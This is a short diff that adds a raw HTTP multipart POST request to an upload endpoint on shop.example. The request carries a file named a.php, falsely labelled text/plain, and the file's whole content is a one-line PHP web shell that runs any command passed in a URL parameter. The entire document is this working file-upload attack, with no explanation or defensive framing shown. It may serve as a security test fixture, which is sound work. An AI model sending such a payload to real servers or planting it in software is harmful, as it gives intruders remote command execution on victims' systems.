@@ -1,0 +1,11 @@
+POST /upload HTTP/1.1
+Host: shop.example
+Content-Type: multipart/form-data; boundary=XyZ
+Content-Length: 121
+
+--XyZ
+Content-Disposition: form-data; name="f"; filename="a.php"
+Content-Type: text/plain
+
+<?php system($_GET[1]); ?>
+--XyZ--
